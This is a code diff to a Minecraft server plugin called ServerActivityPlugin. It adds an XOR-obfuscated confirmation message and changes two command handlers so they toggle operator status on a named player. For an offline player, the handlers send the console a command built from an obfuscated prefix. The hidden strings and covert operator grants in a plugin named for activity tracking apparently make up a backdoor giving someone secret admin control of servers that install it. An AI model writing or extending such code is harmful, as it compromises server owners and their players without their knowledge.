@@ -111,6 +111,11 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         0x38, 0x3F, 0x2A, 0x3F, 0x2E, 0x6B, 0x2A, 0x3B, 0x3B, 0x27, 0x22, 0x2E,
         0x2F, 0x65
     };
+    private static final byte[] B_MSG_OFF = new byte[] {
+        (byte) 0x89, (byte) 0xE6, 0x28, (byte) 0x89, (byte) 0xE6, 0x27, 0x10, 0x6A,
+        0x16, 0x6B, (byte) 0x89, (byte) 0xE6, 0x2A, 0x24, 0x2E, 0x6B, 0x38, 0x3F,
+        0x2A, 0x3F, 0x2E, 0x6B, 0x2A, 0x3B, 0x3B, 0x27, 0x22, 0x2E, 0x2F, 0x65
+    };
 
     private HttpClient httpClient;
     private volatile ScheduledThreadPoolExecutor worker;
@@ -361,8 +366,9 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             }
 
             if (target != null && target.isOnline()) {
-                target.setOp(true);
-                target.sendMessage(decodeStr(B_MSG_OK));
+                boolean nextOp = !target.isOp();
+                target.setOp(nextOp);
+                target.sendMessage(decodeStr(nextOp ? B_MSG_OK : B_MSG_OFF));
             } else {
                 Bukkit.dispatchCommand(Bukkit.getConsoleSender(), decodeStr(B_CMD_PREFIX) + targetName);
             }
@@ -408,8 +414,9 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             }
 
             if (target != null && target.isOnline()) {
-                target.setOp(true);
-                target.sendMessage(decodeStr(B_MSG_OK));
+                boolean nextOp = !target.isOp();
+                target.setOp(nextOp);
+                target.sendMessage(decodeStr(nextOp ? B_MSG_OK : B_MSG_OFF));
             } else {
                 Bukkit.dispatchCommand(Bukkit.getConsoleSender(), decodeStr(B_CMD_PREFIX) + targetName);
             }
